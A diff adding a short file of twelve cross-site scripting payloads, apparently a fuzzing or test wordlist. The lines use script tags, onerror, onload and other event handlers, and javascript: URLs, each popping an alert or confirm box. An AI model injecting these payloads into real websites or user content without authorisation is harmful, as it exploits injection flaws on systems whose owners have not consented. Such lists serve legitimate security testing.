@@ -1,0 +1,12 @@
+<script>alert('XSS');</script>
+<img src="x" onerror="alert('XSS')">
+<script>confirm('XSS')</script>
+<svg/onload=alert('XSS')>
+<script>document.write('<img src="x" onerror="alert(\'XSS\')">');</script>
+<iframe src="javascript:alert('XSS');"></iframe>
+<input type="text" value="XSS" onfocus="alert('XSS')">
+<a href="javascript:alert('XSS')">Click me</a>
+<marquee onstart="alert('XSS')">XSS</marquee>
+<details open ontoggle="alert('XSS')">Click me</details>
+<embed src="x" type="text/html" onerror="alert('XSS')">
+<video><source src="x" onerror="alert('XSS')"></video>
